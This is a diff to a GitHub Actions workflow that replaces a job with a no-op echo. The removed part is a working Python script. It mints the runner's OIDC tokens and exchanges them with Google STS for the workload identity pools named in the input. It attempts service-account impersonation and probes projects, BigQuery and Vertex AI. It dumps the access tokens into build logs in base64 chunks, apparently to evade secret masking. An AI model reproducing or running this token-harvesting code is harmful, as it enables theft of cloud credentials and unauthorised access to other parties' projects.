@@ -1,85 +1,8 @@
 name: mint
 on:
   workflow_dispatch:
-    inputs:
-      cands:
-        description: 'cand json'
-        required: true
-permissions:
-  id-token: write
-  contents: read
 jobs:
-  mint:
+  noop:
     runs-on: ubuntu-latest
     steps:
-      - name: run
-        env:
-          CANDS: ${{ inputs.cands }}
-        run: |
-          python3 - <<'PY'
-          import os, json, urllib.request, urllib.parse, urllib.error, base64
-          cands=json.loads(os.environ['CANDS'])
-          url=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']; rt=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
-          def http(method, u, data=None, headers=None, timeout=25):
-              h=dict(headers or {}); body=None
-              if data is not None:
-                  body=json.dumps(data).encode(); h['Content-Type']='application/json'
-              req=urllib.request.Request(u, data=body, headers=h, method=method)
-              try:
-                  with urllib.request.urlopen(req, timeout=timeout) as r:
-                      return r.status, r.read().decode('utf-8','ignore')
-              except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode('utf-8','ignore')
-              except Exception as e:
-                  return -1, str(e)
-          def emit(tag, s):
-              b=base64.b64encode(s.encode()).decode()
-              for i in range(0, len(b), 240):
-                  print(f"{tag} B64 {i//240} {b[i:i+240]}")
-          for c in cands:
-              cid=c['id']
-              print(f"=== CAND {cid} provider={c['proj']}/{c['pool']}/{c['prov']}")
-              got=False
-              for aud in c['auds']:
-                  u=f"{url}&audience={urllib.parse.quote(aud, safe='')}"
-                  st, resp = http('GET', u, headers={'Authorization': f'Bearer {rt}'})
-                  if st!=200:
-                      print(f"IDT {cid} aud={aud} STATUS {st} BODY {resp[:200]}")
-                      continue
-                  tok=json.loads(resp)['value']
-                  print(f"IDT {cid} aud={aud} OK len={len(tok)}")
-                  body={'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','requested_token_type':'urn:ietf:params:oauth:token-type:access_token','audience':f"//iam.googleapis.com/projects/{c['proj']}/locations/global/workloadIdentityPools/{c['pool']}/providers/{c['prov']}",'subject_token_type':'urn:ietf:params:oauth:token-type:jwt','subject_token':tok,'scope':'https://www.googleapis.com/auth/cloud-platform'}
-                  st2, resp2 = http('POST','https://sts.googleapis.com/v1/token', data=body)
-                  print(f"STS {cid} aud={aud} STATUS {st2} BODY {resp2[:500]}")
-                  if st2==200:
-                      at=json.loads(resp2)['access_token']
-                      print(f"STS {cid} TOKEN len={len(at)}")
-                      emit(f"STSTOK {cid}", at)
-                      st3, resp3 = http('GET','https://oauth2.googleapis.com/tokeninfo?access_token='+urllib.parse.quote(at))
-                      print(f"TI {cid} STATUS {st3} BODY {resp3[:400]}")
-                      if c.get('sa'):
-                          st4, resp4 = http('POST', f"https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/{c['sa']}:generateAccessToken", data={'scope':['https://www.googleapis.com/auth/cloud-platform']}, headers={'Authorization': f'Bearer {at}'})
-                          print(f"GAT {cid} STATUS {st4} BODY {resp4[:500]}")
-                          if st4!=200:
-                              st4b, resp4b = http('POST', f"https://iamcredentials.googleapis.com/v1/projects/{c['proj']}/serviceAccounts/{c['sa']}:generateAccessToken", data={'scope':['https://www.googleapis.com/auth/cloud-platform']}, headers={'Authorization': f'Bearer {at}'})
-                              print(f"GAT2 {cid} STATUS {st4b} BODY {resp4b[:500]}")
-                              if st4b==200:
-                                  st4, resp4 = st4b, resp4b
-                          if st4==200:
-                              at2=json.loads(resp4)['accessToken']
-                              emit(f"GATTOK {cid}", at2)
-                              st5, resp5 = http('GET','https://cloudresourcemanager.googleapis.com/v1/projects', headers={'Authorization': f'Bearer {at2}'})
-                              print(f"CRM {cid} STATUS {st5} BODY {resp5[:600]}")
-                              st7, resp7 = http('GET', f"https://bigquery.googleapis.com/bigquery/v2/projects/{c['proj_id']}/datasets", headers={'Authorization': f'Bearer {at2}'})
-                              print(f"BQDS {cid} STATUS {st7} BODY {resp7[:400]}")
-                              if c.get('proj_id'):
-                                  vbody={'contents':[{'role':'user','parts':[{'text':'Reply with exactly OK'}]}]}
-                                  st6, resp6 = http('POST', f"https://aiplatform.googleapis.com/v1/projects/{c['proj_id']}/locations/global/publishers/google/models/gemini-4-argon:generateContent", data=vbody, headers={'Authorization': f'Bearer {at2}'}, timeout=40)
-                                  print(f"VERTEX {cid} STATUS {st6} BODY {resp6[:600]}")
-                                  if st6==200: emit(f"VERTEXBODY {cid}", resp6[:2000])
-                      got=True
-                      break
-              if not got:
-                  print(f"RESULT {cid} no-sts200")
-          print("DONE")
-          PY
+      - run: echo noop
